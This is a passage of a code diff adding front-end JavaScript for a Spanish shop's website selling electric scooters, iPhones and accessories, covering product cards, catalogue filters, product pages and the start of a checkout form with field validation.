+  casco: `<path d="M18 66a32 32 0 0 1 64 0z" fill="#2c2342" stroke="#8f3dff" stroke-width="1.5"/><path d="M26 58a26 26 0 0 1 48 0" stroke="#a866ff" stroke-width="4" fill="none"/><rect x="14" y="64" width="72" height="8" rx="4" fill="#3d3357"/><rect x="74" y="54" width="8" height="6" rx="2" fill="#ff5a3c"/>`,
+  candado: `<path d="M36 46V34a14 14 0 0 1 28 0v12" stroke="#d8d0ea" stroke-width="6" fill="none"/><rect x="26" y="44" width="48" height="40" rx="8" fill="#8f3dff"/><circle cx="50" cy="60" r="5" fill="#0d0c12"/><rect x="48" y="62" width="4" height="10" fill="#0d0c12"/>`
+};
+const draw = p => p.cat === 'accesorio'
+  ? '<svg viewBox="0 0 100 100" aria-hidden="true">' + (ACC[p.icono] || '') + '</svg>'
+  : '<svg viewBox="0 0 200 200" aria-hidden="true">' + (p.cat === 'iphone' ? phone(p.hex, esPro(p)) : scooter(p.hex)) + '</svg>';
+const pic = (p, i) => p.fotos && p.fotos.length ? `<img src="${esc(p.fotos[i || 0])}" alt="${esc(titulo(p))}" loading="lazy">` : draw(p);
+
+/* ---------- tarjetas ---------- */
+const card = p => `<article class="card"><a class="cl" href="#producto/${p.id}"><div class="pic">${pic(p)}${tagTipo(p)}${p.vendido ? '<div class="sold"><span>Vendido</span></div>' : ''}</div>
+  <div class="cb"><div class="name">${esc(titulo(p))}</div><div class="spec">${esc(sub(p))}</div>${dgtChip(p)}${p.cat !== 'accesorio' ? `<div class="gar">${icShield(14)}<span>${esc(garantia(p))}</span></div>` : ''}<div class="price">${eur(p.precio)}${p.antes ? `<s><span class="sr">Antes </span>${eur(p.antes)}</s>` : ''}</div></div></a>
+  <div class="ca">${p.vendido ? '<span class="btn s sm dis" aria-hidden="true">Vendido</span>' : `<a class="btn p sm" href="#comprar/${p.id}" aria-label="Comprar: ${esc(titulo(p))}">Comprar</a>`}<a class="btn w sm ico" href="${wa(p.vendido ? 'Hola, he visto que ' + titulo(p) + ' está vendido. ¿Tenéis algo parecido?' : 'Hola, tengo una duda sobre: ' + titulo(p) + ' (' + eur(p.precio) + ')')}" target="_blank" rel="noopener" aria-label="Preguntar por WhatsApp sobre ${esc(titulo(p))}">${waIco(20)}</a></div></article>`;
+
+const hayTipo = (cat, tipo) => PRODUCTOS.some(p => (!cat || p.cat === cat) && p.tipo === tipo && !p.vendido);
+const TICKER = ['Patinetes eléctricos', ...(hayTipo('iphone', 'nuevo') ? ['iPhones nuevos'] : []), ...(hayTipo('', 'reacondicionado') ? ['Reacondicionados'] : []), 'iPhones revisados', 'Compramos tu iPhone', ...(HAY_ACC ? ['Accesorios'] : []), 'Envío a domicilio', 'Garantía por escrito', 'Te asesoramos por WhatsApp'];
+const ticker = () => { const ul = TICKER.map(t => `<li>${t}</li>`).join(''); return `<div class="tickwrap${tickParada ? ' paused' : ''}"><div class="ticker"><div class="track"><ul>${ul}</ul><ul aria-hidden="true">${ul}</ul></div></div><button type="button" class="tpause" data-act="tick" aria-pressed="${tickParada}" aria-label="Parar la cinta de servicios">${tickParada ? ICO_PLAY : ICO_PAUSA}</button></div>`; };
+let tickParada = false;
+const ICO_PAUSA = '<svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><rect x="6" y="5" width="4" height="14" rx="1"/><rect x="14" y="5" width="4" height="14" rx="1"/></svg>';
+const ICO_PLAY = '<svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M8 5v14l11-7z"/></svg>';
+
+/* ---------- vistas ---------- */
+function vInicio() {
+  const dest = PRODUCTOS.filter(p => p.destacado && !p.vendido).sort(porCategoria).slice(0, 4);
+  /* escaparate de patinetes: todos los que no están vendidos */
+  const pats = PRODUCTOS.filter(p => p.cat === 'patinete' && !p.vendido).sort(recomendados);
+  const minPat = pats.length ? Math.min(...pats.map(p => p.precio)) : 0;
+  const scard = p => `<li><a class="sc" href="#producto/${p.id}"><div class="pic">${pic(p)}${tagTipo(p)}</div><div class="scb"><span class="name">${esc(titulo(p))}</span><span class="spec">${esc(sub(p))}</span>${dgtChip(p)}<span class="price">${eur(p.precio)}</span><span class="go" aria-hidden="true">Ver patinete →</span></div></a></li>`;
+  const escaparate = pats.length ? `<section class="g sec scsec" aria-labelledby="scTit"><div class="in">
+    <div class="head"><div><p class="eyebrow">Patinetes eléctricos</p><h2 id="scTit">Elige tu patinete</h2><p class="lead">${pats.length === 1 ? 'Un patinete eléctrico' : pats.length + ' patinetes eléctricos'} con garantía y envío a domicilio. Todos tienen certificado de la DGT para circular por la calle.</p></div><p class="scfrom">Desde <b>${eur(minPat)}</b></p></div>
+    <ul class="scroll" aria-label="Patinetes disponibles">${pats.map(scard).join('')}</ul>
+    <div class="btns" style="margin-top:18px"><a class="btn p" href="#catalogo/patinete">${pats.length === 1 ? 'Ver el patinete' : 'Ver los ' + pats.length + ' patinetes'}</a><a class="btn w" href="${wa('Hola, quiero información sobre vuestros patinetes eléctricos.')}" ${NB}>${waIco(20)}Pregúntanos por WhatsApp</a></div>
+  </div></section>` : '';
+  const res = CONFIG.resenas.length
+    ? `<div class="reviews">${CONFIG.resenas.slice(0, 6).map(r => `<div class="review"><div class="stars" aria-label="${r.estrellas} de 5 estrellas">${'★'.repeat(r.estrellas)}${'☆'.repeat(5 - r.estrellas)}</div><p>${esc(r.texto)}</p><small>${esc(r.nombre)} · ${esc(r.fecha || '')} · Reseña de Google</small></div>`).join('')}</div><p class="disc">Reseñas copiadas tal cual de nuestra ficha de Google. Google no permite comprobar que cada autor nos haya comprado.${CONFIG.enlaceResenasGoogle ? ` <a href="${esc(CONFIG.enlaceResenasGoogle)}" target="_blank" rel="noopener">Ver todas en Google</a>` : ''}</p>`
+    : `<div class="empty-r"><div><h3>¿Ya nos conoces?</h3><p>Tu opinión ayuda a otros clientes a decidir. Cuéntanos qué tal te atendimos.</p></div><div class="btns">${CONFIG.enlaceResenasGoogle ? `<a class="btn p" href="${esc(CONFIG.enlaceResenasGoogle)}" target="_blank" rel="noopener">Ver reseñas en Google</a>` : `<a class="btn w" href="${wa('Hola, quería dejaros mi opinión:')}" target="_blank" rel="noopener">${waIco(20)}Danos tu opinión</a>`}</div></div>`;
+  const marca = CONFIG.logo
+    ? `<div class="wordmark"><img src="${esc(CONFIG.logo)}" alt="${esc(CONFIG.nombre)}: patinetes, móviles, tecnología y mucho más" width="720" height="338"></div>`
+    : '';
+  /* «Desde X €»: se calcula solo con los productos que no están vendidos */
+  const desde = c => { const L = PRODUCTOS.filter(p => p.cat === c && !p.vendido).map(p => p.precio); return L.length ? `<span class="from">Desde <b>${eur(Math.min(...L))}</b></span>` : ''; };
+  return `<section class="hero g"><div class="in">
+    ${marca}
+    <h1><span class="brush">Patinetes eléctricos</span> e iPhones con envío a domicilio</h1>
+    <div class="btns"><a class="btn p" href="#catalogo/patinete">Ver patinetes</a><a class="btn s" href="#catalogo/iphone">Ver iPhones</a></div>
+    ${pats.length ? `<ul class="hsc" aria-label="Algunos de nuestros patinetes">${pats.slice(0, 4).map(p => `<li><a href="#producto/${p.id}" aria-label="${esc(titulo(p))}, ${eur(p.precio)}">${p.fotos && p.fotos.length ? `<img src="${esc(p.fotos[0])}" alt="" width="300" height="300">` : `<svg viewBox="0 0 200 200" aria-hidden="true">${scooter('#a866ff')}</svg>`}<span class="hp" aria-hidden="true">${eur(p.precio)}</span></a></li>`).join('')}</ul>` : ''}
+    <a class="heroalt" href="#vende">¿Quieres vender tu iPhone? <span>Te lo compramos →</span></a>
+    <div class="facts"><span>${icChat(18)}Te asesoramos por WhatsApp</span><span>${icShield(18)}Garantía de ${esc(CONFIG.garantiaPropia)} propia</span><span>${icTruck(18)}Envío a domicilio</span></div>
+  </div></section>
+  ${ticker()}
+  ${escaparate}
+  <section class="g sec"${pats.length ? ' style="padding-top:0"' : ''}><div class="in">
+    <div class="head"><div><p class="eyebrow">Elige por dónde empezar</p><h2>¿Qué estás buscando?</h2></div></div>
+    <div class="tiles">
+      <a class="tile t-big" href="#catalogo/patinete"><span class="num" aria-hidden="true">01</span><svg class="art" viewBox="0 0 200 200" aria-hidden="true">${scooter('#a866ff')}</svg><h3>Patinetes eléctricos</h3><p>Con garantía y envío a domicilio. Todos con certificado de la DGT.</p>${desde('patinete')}<span class="go">Ver patinetes →</span></a>
+      <a class="tile${HAY_ACC ? '' : ' t-wide'}" href="#catalogo/iphone"><span class="num" aria-hidden="true">02</span><svg class="art" viewBox="0 0 200 200" aria-hidden="true">${phone('#8f3dff', true)}</svg><h3>iPhones</h3><p>Revisados a mano y con garantía</p>${desde('iphone')}<span class="go">Ver iPhones →</span></a>
+      ${HAY_ACC ? '' : '<!--'}<a class="tile" href="#catalogo/accesorio"><span class="num" aria-hidden="true">03</span><svg class="art" viewBox="0 0 100 100" aria-hidden="true">${ACC.cargador}</svg><h3>Accesorios</h3><p>Fundas, cargadores, cascos y candados</p>${desde('accesorio')}<span class="go">Ver accesorios →</span></a>${HAY_ACC ? '' : '-->'}
+      <a class="tile t-sell" href="#vende"><span class="num" aria-hidden="true">${HAY_ACC ? '04' : '03'}</span><svg class="art" viewBox="0 0 100 100" aria-hidden="true"><circle cx="50" cy="50" r="40" fill="#09080d" stroke="#d8c2ff" stroke-width="3"/><text x="50" y="64" text-anchor="middle" font-family="Barlow Condensed,Arial Narrow,sans-serif" font-style="italic" font-weight="800" font-size="44" fill="#fff">€</text></svg><h3>Vende tu iPhone</h3><p>Te hacemos una oferta y pagas menos por el nuevo</p><span class="go">Pedir oferta →</span></a>
+    </div>
+  </div></section>
+  <section class="g" style="padding-bottom:clamp(44px,7vw,92px)"><div class="in trust">
+    <div><span class="ic">${icShield(24)}</span><span><b>Garantía de ${esc(CONFIG.garantiaPropia)} propia</b>Además de la garantía legal, en todo lo que vendemos. Por escrito.</span></div>
+    <div><span class="ic">${icSearch(24)}</span><span><b>Revisado antes de venderlo</b>Cada iPhone pasa nuestras pruebas antes de salir a la venta.</span></div>
+    <a href="${wa('Hola, tengo una pregunta:')}" ${NB}><span class="ic">${icChat(24)}</span><span><b>¿Dudas antes de comprar?</b>Te mandamos más fotos y te respondemos por WhatsApp.<span class="go">Escríbenos →</span></span></a>
+    <div><span class="ic">${icTruck(24)}</span><span><b>Te lo enviamos a casa</b>Pagas online con ${pagoTxt()} y te lo enviamos a la península. Tienes 14 días para devolverlo.</span></div>
+  </div></section>
+  <section class="g sec" style="padding-top:0"><div class="in">
+    <div class="head"><div><p class="eyebrow">Nuestra selección</p><h2>Destacados</h2></div><a class="more" href="#catalogo">Ver todo el catálogo →</a></div>
+    <div class="grid g4">${dest.map(card).join('')}</div>
+    <div class="rsv">
+      <div><h3>Cómpralo online, te lo llevamos a casa</h3><p>Envío a domicilio a toda la península.</p></div>
+      <ol class="rsteps">
+        <li><span><b>Elige y pulsa «Comprar»</b>Pones tu dirección y pagas con ${pagoTxt()}.</span></li>
+        <li><span><b>Lo preparamos y te lo enviamos</b>${esc(CONFIG.plazoEnvio ? 'Plazo orientativo: ' + CONFIG.plazoEnvio + (CONFIG.plazoEnvioPatinete ? ' (patinetes: ' + CONFIG.plazoEnvioPatinete + ')' : '') + ' desde el pago.' : 'Te avisamos cuando salga.')}</span></li>
+        <li><span><b>14 días para devolverlo</b>Y tu garantía por escrito, junto con tu factura.</span></li>
+      </ol>
+    </div>
+  </div></section>
+  ${pats.length ? `<section class="g sec" style="padding-top:0"><div class="in">
+    <div class="head"><div><p class="eyebrow">Patinetes sin sorpresas</p><h2>Antes de llevarte tu patinete</h2></div><a class="more" href="#catalogo/patinete">Ver los patinetes →</a></div>
+    <div class="checks">
+      <div data-n="01"><h3>Más fotos si las necesitas</h3><p>Te mandamos más fotos por WhatsApp y resolvemos tus dudas antes de que decidas.</p></div>
+      <div data-n="02"><h3>Certificado DGT, claro</h3><p>Todos nuestros patinetes tienen certificado de circulación de la DGT, y lo verás indicado en cada ficha.</p></div>
+      <div data-n="03"><h3>Estado real</h3><p>Te contamos sus marcas de uso tal cual, y las fotos son del patinete concreto que te llevas.</p></div>
+      <div data-n="04"><h3>Garantía por escrito</h3><p>${esc('Garantía ' + CONFIG.garantiaUsados + ' + ' + CONFIG.garantiaPropia + ' propia')}, por escrito junto con tu factura.</p></div>
+    </div>
+  </div></section>` : ''}
+  <section class="buy g"><div class="in buyin">
+    <div><p class="eyebrow" style="color:#e2d2ff">Compramos tu iPhone</p><h2>¿Tienes un iPhone que ya no usas? Te lo compramos</h2>
+      <p class="lead">Cuéntanos qué modelo tienes y te mandamos una oferta orientativa por WhatsApp. La oferta final te la confirmamos después de revisarlo.</p>
+      <div class="btns"><a class="btn p" href="#vende">Pedir mi oferta</a></div></div>
+    <ol class="bsteps">
+      <li><span><b>Rellena el formulario</b><span>Modelo, capacidad, estado y batería. Un minuto.</span></span></li>
+      <li><span><b>Recibe una oferta orientativa</b><span>Te contestamos por WhatsApp.</span></span></li>
+      <li><span><b>Lo revisamos y cobras</b><span>Te indicamos por WhatsApp cómo hacérnoslo llegar. Tras revisarlo, te pagamos o lo descontamos de tu próximo iPhone.</span></span></li>
+    </ol>
+  </div></section>
+  <section class="g sec"><div class="in">
+    <div class="head"><div><p class="eyebrow">Sin sorpresas</p><h2>Así revisamos cada iPhone</h2><p class="lead">Lo que pone en la ficha es lo que te llevas. Si tienes dudas, te mandamos más fotos por WhatsApp.</p></div></div>
+    <div class="checks">
+      <div data-n="01"><h3>IMEI y bloqueo</h3><p>Comprobamos que no tiene bloqueo de operador ni de iCloud y que «Buscar mi iPhone» está desactivado.</p></div>
+      <div data-n="02"><h3>Batería medida</h3><p>Te decimos la salud real de la batería en %, tal como la muestra el propio iPhone.</p></div>
+      <div data-n="03"><h3>Pruebas completas</h3><p>Pantalla, cámaras, altavoces, micrófono, carga, Face ID o Touch ID y botones.</p></div>
+      <div data-n="04"><h3>Limpio y listo</h3><p>Lo entregamos restaurado de fábrica, limpio y con su garantía por escrito.</p></div>
+    </div>
+  </div></section>
+  <section class="g sec" style="padding-top:0"><div class="in"><div class="head"><div><p class="eyebrow">Opiniones</p><h2>Lo que dicen nuestros clientes</h2></div></div>${res}</div></section>
+  <section class="g sec" style="padding-top:0"><div class="in">
+    <div class="head"><div><p class="eyebrow">¿Hablamos?</p><h2>Escríbenos o llámanos</h2><p class="lead">Te asesoramos por WhatsApp o por teléfono, antes y después de comprar.</p></div></div>
+    <div class="btns"><a class="btn w" href="${wa('Hola, tengo una pregunta:')}" target="_blank" rel="noopener">${waIco(20)}Escríbenos por WhatsApp</a><a class="btn s" href="tel:+${CONFIG.whatsapp}">${icPhone(18)}Llamar al ${esc(CONFIG.telefono)}</a></div>
+  </div></section>`;
+}
+
+const F = {cat:'todos', q:'', tipo:'todos', estado:'todos', modelo:'todos', max:0, orden:'relevancia', vendidos:false};
+const norm = s => String(s ?? '').toLowerCase().normalize('NFD').replace(/[̀-ͯ]/g, '');
+const textoBusqueda = p => norm([titulo(p), p.color, p.desc, TIPO[p.tipo], p.estado, CAT[p.cat], p.cap].join(' '));
+function vCatalogo(cat) {
+  const nueva = CAT[cat] ? cat : 'todos';
+  if (nueva !== F.cat) F.modelo = 'todos';
+  F.cat = nueva;
+  const precioMax = Math.ceil(Math.max(...PRODUCTOS.map(p => p.precio)) / 50) * 50;
+  if (!F.max) F.max = precioMax;
+  const base = PRODUCTOS.filter(p => F.cat === 'todos' || p.cat === F.cat);
+  /* los filtros solo ofrecen opciones que de verdad tienen productos en esta categoría */
+  const visibles = base.filter(p => F.vendidos || !p.vendido);
+  const tiposHay = ['nuevo', 'reacondicionado'].filter(k => visibles.some(p => p.tipo === k));
+  if (!tiposHay.includes(F.tipo)) F.tipo = 'todos';
+  const estadosHay = ['Nuevo', 'Como nuevo', 'Bueno', 'Aceptable'].filter(e => visibles.some(p => p.estado === e));
+  if (!estadosHay.includes(F.estado)) F.estado = 'todos';
+  const modelos = [...new Set([...base].sort(porCategoria).map(nombreModelo).filter(Boolean))];
+  const opt = (v, t, cur) => `<option value="${esc(v)}" ${v === cur ? 'selected' : ''}>${esc(t)}</option>`;
+  const intro = {todos: 'Patinetes eléctricos' + (HAY_ACC ? ', iPhones revisados a mano y accesorios' : ' e iPhones revisados a mano') + '. Todo con garantía. Todos los patinetes, con certificado de la DGT.', iphone: 'Cada uno revisado a mano, con la batería medida y garantía por escrito.', patinete: 'Patinetes eléctricos con garantía y envío a domicilio. Todos tienen certificado de la DGT para circular por la vía pública.', accesorio: 'Fundas, cargadores, cascos y candados para tu iPhone o tu patinete.'}[F.cat];
+  return `<section class="g pagehead"><div class="in">
+    <div class="crumb"><a href="#inicio">Inicio</a> › ${F.cat === 'todos' ? 'Catálogo' : CAT[F.cat]}</div>
+    <h1>${F.cat === 'todos' ? 'Todo el catálogo' : CAT[F.cat]}</h1>
+    <p class="lead">${intro}</p>
+  </div></section>
+  <section class="g sec" style="padding-top:24px"><div class="in cat">
+      <div class="filters">
+        <label class="search"><span class="sr">Buscar en el catálogo</span>${icLupa(18)}<input type="search" id="fq" value="${esc(F.q)}" placeholder="Busca modelo, color…" autocomplete="off" enterkeyhint="search"></label>
+        <div class="chips" id="fcat" role="group" aria-label="Categoría">${[['todos','Todo'],['patinete','Patinetes'],['iphone','iPhone'],['accesorio','Accesorios']].filter(([v]) => v === 'todos' || CAT[v]).map(([v,t]) => `<button class="chip" data-cat="${v}" aria-pressed="${F.cat === v}">${t}</button>`).join('')}</div>
+        <details class="fx" ${innerWidth >= 1060 ? 'open' : ''}><summary>${I('<path d="M4 6h16M7 12h10M10 18h4"/>', 18, 2.2)}Filtrar y ordenar</summary><div class="fxin">
+        ${tiposHay.length ? `<label class="f">Tipo<select id="ftipo">${opt('todos','Todos',F.tipo)}${tiposHay.map(k => opt(k, TIPO[k], F.tipo)).join('')}</select></label>` : ''}
+        <label class="f">Estado<select id="festado">${opt('todos','Todos',F.estado)}${estadosHay.map(e => opt(e,e,F.estado)).join('')}</select></label>
+        ${modelos.length ? `<label class="f">Modelo<select id="fmodelo">${opt('todos','Todos',F.modelo)}${modelos.map(m => opt(m,m,F.modelo)).join('')}</select></label>` : ''}
+        <label class="f">Precio máximo: <span id="fmaxv">${eur(F.max)}</span><input type="range" id="fmax" min="0" max="${precioMax}" step="10" value="${F.max}"></label>
+        <label class="f">Ordenar<select id="forden">${opt('relevancia','Recomendados',F.orden)}${opt('asc','Precio: de menor a mayor',F.orden)}${opt('desc','Precio: de mayor a menor',F.orden)}</select></label>
+        <label class="check"><input type="checkbox" id="fvend" ${F.vendidos ? 'checked' : ''}> Mostrar también vendidos</label>
+        </div></details>
+      </div>
+      <div><div class="count" id="count" aria-live="polite"></div><div class="grid" id="cgrid"></div></div>
+  </div></section>`;
+}
+function pintarCatalogo() {
+  const q = norm(F.q).trim().split(/\s+/).filter(Boolean);
+  let L = PRODUCTOS.filter(p => (F.cat === 'todos' || p.cat === F.cat) && q.every(w => textoBusqueda(p).includes(w)) && (F.tipo === 'todos' || p.tipo === F.tipo) && (F.estado === 'todos' || p.estado === F.estado)
+    && (F.modelo === 'todos' || nombreModelo(p) === F.modelo) && p.precio <= F.max && (F.vendidos || !p.vendido));
+  if (F.orden === 'asc') L.sort((a, b) => a.precio - b.precio);
+  else if (F.orden === 'desc') L.sort((a, b) => b.precio - a.precio);
+  else L.sort(recomendados);
+  $('#count').textContent = L.length === 1 ? '1 producto' : L.length + ' productos';
+  $('#cgrid').innerHTML = L.length ? L.map(card).join('') : `<div class="note" style="grid-column:1/-1"><b>No hay productos con estos filtros.</b> Prueba a quitar alguno, o pregúntanos: a veces nos llega género que aún no está en la web.<div class="btns" style="margin-top:12px"><button type="button" class="btn s sm" data-act="reset">Quitar filtros</button><a class="btn w sm" href="${wa('Hola, busco algo que no veo en la web:' + (F.q.trim() ? ' ' + F.q.trim() : ''))}" ${NB}>${waIco(18)}Preguntar por WhatsApp</a></div></div>`;
+}
+
+function vProducto(id) {
+  const p = PRODUCTOS.find(x => x.id === id);
+  if (!p) return `<section class="g sec"><div class="in"><h1>No encontramos este producto</h1><p class="lead">Puede que ya se haya vendido.</p><div class="btns"><a class="btn p" href="#catalogo">Ver el catálogo</a><a class="btn w" href="${wa('Hola, buscaba un producto que ya no aparece en la web:')}" target="_blank" rel="noopener">${waIco(20)}Preguntar por WhatsApp</a></div></div></section>`;
+  const filas = (p.cat === 'iphone'
+    ? [['Modelo', p.modelo], ['Capacidad', p.cap], ['Color', p.color], ['Tipo', TIPO[p.tipo]], ['Estado', p.estado], ['Salud de la batería', num(p.bateria) ? p.bateria + ' %' : ''], ['Libre de operador', p.libre === true ? 'Sí' : p.libre === false ? 'No' : ''], ['Garantía', garantia(p)]]
+    : p.cat === 'patinete'
+    ? [['Marca', p.marca], ['Modelo', p.modelo], ['Autonomía', num(p.autonomia) ? 'Hasta ' + p.autonomia + ' km (dato de fábrica)' : ''], ['Velocidad máxima', num(p.velocidad) ? p.velocidad + ' km/h de fábrica' + (p.velocidad > 25 ? '; en vía pública, máximo 25 km/h' : '') : ''], ['Potencia', num(p.potencia) ? p.potencia + ' W' : ''], ['Peso', num(p.peso) ? p.peso + ' kg' : ''], ['Tipo', TIPO[p.tipo]], ['Estado', p.estado + (num(p.km) ? ' (' + p.km + ' km recorridos)' : '')], ['Certificado DGT', DGT_FILA[dgtEstado(p)]], ['Garantía', garantia(p)]]
+    : [['Descripción', p.desc], ['Estado', 'Nuevo'], ['Garantía', '3 años']])
+    .filter(([, v]) => v !== '' && v != null);
+  const w1 = s => norm(String(s).split(/[\s.]/)[0]);
+  const yaEsta = new Set(filas.map(([k]) => w1(k)));
+  filas.push(...(p.specs || []).filter(([k, v]) => v && !yaEsta.has(w1(k))));
+  const detalles = p.cat === 'accesorio' ? '' : [
+      p.desc ? `<p class="pdesc">${esc(p.desc)}</p>` : '',
+      p.incluye ? `<div class="opt">${ok}<span><b>Incluye</b>${esc(p.incluye)}</span></div>` : ''
+    ].join('');
+  const pregunta = p.cat === 'iphone' ? '¿Tienes dudas sobre este iPhone?' : p.cat === 'patinete' ? '¿Tienes dudas sobre este patinete?' : '¿Tienes dudas sobre este accesorio?';
+  const thumbs = p.fotos && p.fotos.length > 1 ? `<div class="thumbs">${p.fotos.map((f, i) => `<button type="button" data-thumb="${i}" aria-label="Ver foto ${i + 1}"><img src="${esc(f)}" alt=""></button>`).join('')}</div>` : '';
+  /* aviso del certificado DGT: sin certificado va arriba, junto a los botones; con certificado, abajo */
+  const dgtArriba = p.cat === 'patinete' && dgtEstado(p) === 'no';
+  const aviso = p.cat === 'patinete' ? avisoDGT(p)
+    : p.cat === 'iphone' && p.tipo !== 'nuevo' ? `<div class="note"><b>Revisado por nosotros:</b> sin bloqueo de iCloud ni de operador, batería medida y pruebas completas. Te lo entregamos restaurado de fábrica.</div>` : '';
+  const pc = Math.max(0, Math.min(100, p.bateria));
+  const bat = p.cat === 'iphone' && num(p.bateria) ? `<div class="pp"><div class="ph"><span>Salud de la batería</span><b>${p.bateria} %</b></div><div class="bb" role="img" aria-label="Salud de la batería: ${p.bateria} %"><span style="width:${pc}%"></span></div><p class="small">${p.tipo === 'nuevo' ? 'iPhone nuevo, con la batería sin estrenar.' : 'Medida por nosotros, tal como la muestra el propio iPhone en Ajustes › Batería.'}</p></div>` : '';
+  const ESC = ['Aceptable', 'Bueno', 'Como nuevo', 'Nuevo'], ei = ESC.indexOf(p.estado);
+  const escala = p.cat === 'accesorio' ? '' : `<div class="pp"><div class="ph"><span>Estado</span><b>${esc(p.estado)}</b></div>
+    <div class="scale" aria-hidden="true">${ESC.map((e, i) => `<span class="${i === ei ? 'on' : i < ei ? 'done' : ''}">${e}</span>`).join('')}</div>${ESTADO_TXT[p.estado] ? `<p class="small">${esc(ESTADO_TXT[p.estado])}</p>` : ''}</div>`;
+  const pills = (TIPO[p.tipo] ? `<span class="pill v">${TIPO[p.tipo]}</span>` : '')
+    + (p.cat === 'iphone' && p.libre ? '<span class="pill">Libre de operador</span>' : '')
+    + (p.cat === 'patinete' ? `<span class="pill${dgtEstado(p) === 'si' ? '' : ' nodgt'}">${DGT_PILL[dgtEstado(p)]}</span>` : '')
+    + (p.cat === 'iphone' && p.tipo !== 'nuevo' ? '<span class="pill rv">Revisado por nosotros</span>' : '');
+  const msgDuda = p.vendido ? 'Hola, he visto que ' + titulo(p) + ' está vendido. ¿Tenéis algo parecido?' : 'Hola, tengo una duda sobre: ' + titulo(p) + ' (' + eur(p.precio) + ')';
+  /* mismo orden que el catálogo: destacados y patinetes con certificado DGT primero */
+  const rel = PRODUCTOS.filter(x => x.cat === p.cat && x.id !== p.id && !x.vendido).sort(recomendados).slice(0, 4);
+  return `<section class="g sec" style="padding-top:clamp(20px,3vw,36px)"><div class="in">
+    <div class="crumb"><a href="#inicio">Inicio</a> › <a href="#catalogo/${p.cat}">${CAT[p.cat]}</a> › ${esc(titulo(p))}</div>
+    <div class="prod">
+      <div class="gal"><div class="pic" id="mainpic">${pic(p)}${p.vendido ? '<div class="sold"><span>Vendido</span></div>' : ''}</div>${thumbs}</div>
+      <div>
+        <div class="pills">${pills}</div>
+        <h1>${esc(titulo(p))}</h1>
+        <div class="spec" style="font-size:16px">${esc(sub(p))}</div>
+        <div class="bigprice">${eur(p.precio)}${p.antes ? `<s><span class="sr">Antes </span>${eur(p.antes)}</s>` : ''}<span class="iva">IVA incluido</span></div>
+        <div class="gar" style="font-size:14.5px">${icShield(16)}<span>${esc(garantia(p))}</span></div>
+        <div class="col" id="pcta">
+          ${p.vendido ? '<button class="btn p" disabled>Vendido</button>' : `<a class="btn p" href="#comprar/${p.id}" data-buy>Comprar</a>`}
+          <a class="btn w" href="${wa(msgDuda)}" target="_blank" rel="noopener">${waIco(20)}${p.vendido ? 'Pregúntanos por uno parecido' : pregunta}</a>
+        </div>
+        ${dgtArriba ? aviso : ''}
+        ${detalles ? `<div class="pp"><p class="pt">${p.cat === 'iphone' ? 'Sobre este iPhone' : 'Sobre este patinete'}</p>${detalles}</div>` : ''}
+        ${bat}${escala}
+        <div class="pp"><p class="pt">Envío</p>
+          <div class="opt">${icTruck(22)}<span><b>Envío a domicilio · ${envioTxt(p)}</b>${esc(envioDetalle(p))}</span></div>
+        </div>
+        <div class="pp"><div class="opt">${icShield(22)}<span><b>${esc(p.cat === 'accesorio' ? '3 años de garantía' : garantia(p))}</b>${p.cat === 'accesorio' ? 'Garantía legal de 3 años en productos nuevos.' : 'Además de la garantía legal, te damos ' + esc(CONFIG.garantiaPropia) + ' de garantía propia, por escrito junto con tu factura.'} <a class="more" href="#legal/garantia">Cómo funciona</a></span></div></div>
+        <div style="overflow-x:auto"><table class="specs"><caption class="sr">Características</caption>${filas.map(([k, v]) => `<tr><th scope="row">${esc(k)}</th><td>${esc(v)}</td></tr>`).join('')}</table></div>
+        ${dgtArriba ? '' : aviso}
+      </div>
+    </div>
+  </div></section>
+  ${rel.length ? `<section class="g sec" style="padding-top:0"><div class="in"><div class="head"><h2>También te puede interesar</h2><a class="more" href="#catalogo/${p.cat}">Ver ${{iphone: 'iPhones', patinete: 'patinetes eléctricos', accesorio: 'accesorios'}[p.cat] || 'más'} →</a></div><div class="grid g4">${rel.map(card).join('')}</div></div></section>` : ''}
+  ${p.vendido ? '' : `<div class="buybar" id="buybar"><div class="bp"><span>${esc(titulo(p))}</span><b>${eur(p.precio)}</b></div><a class="btn p" href="#comprar/${p.id}" aria-label="Comprar: ${esc(titulo(p))}">Comprar</a></div>`}`;
+}
+
+/* ---------- pasarela de compra: #comprar/ID (un solo producto, siempre 1 unidad, siempre con envío a domicilio) ----------
+   SEGURIDAD: los datos de envío solo se guardan en memoria mientras la página está abierta (nunca en el navegador),
+   y los datos de la tarjeta no se guardan ni se envían a ningún sitio: se borran al salir de la página. */
+let compra = {id: '', paso: 1, env: {}, procesando: false};
+const CAMPOS_ENV = ['eNom', 'eMail', 'eTel', 'eDir', 'eCp', 'eCiu', 'eProv'];
+const CAMPOS_PAGO = ['dTit', 'dNum', 'dCad', 'dCvc'];
+const dig = v => String(v || '').replace(/\D/g, '');
+/* móvil español: quita espacios y el prefijo +34 o 0034 */
+const movil = v => { const d = dig(v); return d.length === 11 && d.startsWith('34') ? d.slice(2) : d.length === 13 && d.startsWith('0034') ? d.slice(4) : d; };
+/* provincia según las dos primeras cifras del código postal (01 Álava ... 52 Melilla) */
+const PROVINCIAS = ['Álava', 'Albacete', 'Alicante', 'Almería', 'Ávila', 'Badajoz', 'Illes Balears', 'Barcelona', 'Burgos', 'Cáceres', 'Cádiz', 'Castellón', 'Ciudad Real', 'Córdoba', 'A Coruña', 'Cuenca', 'Girona', 'Granada', 'Guadalajara', 'Gipuzkoa', 'Huelva', 'Huesca', 'Jaén', 'León', 'Lleida', 'La Rioja', 'Lugo', 'Madrid', 'Málaga', 'Murcia', 'Navarra', 'Ourense', 'Asturias', 'Palencia', 'Las Palmas', 'Pontevedra', 'Salamanca', 'Santa Cruz de Tenerife', 'Cantabria', 'Segovia', 'Sevilla', 'Soria', 'Tarragona', 'Teruel', 'Toledo', 'Valencia', 'Valladolid', 'Bizkaia', 'Zamora', 'Zaragoza', 'Ceuta', 'Melilla'];
+const provCP = cp => /^\d{5}$/.test(cp) ? PROVINCIAS[+cp.slice(0, 2) - 1] || '' : '';
+const fueraPeninsula = cp => ['07', '35', '38', '51', '52'].includes(cp.slice(0, 2));   // Baleares, Canarias, Ceuta y Melilla
+/* comprobaciones de cada campo: devuelven el mensaje de error, o '' si está bien */
+const VALIDA = {
+  eNom: v => v.trim().length < 3 ? 'Escribe tu nombre y apellidos.' : !/\S\s+\S/.test(v.trim()) ? 'Escribe tu nombre y al menos un apellido.' : '',
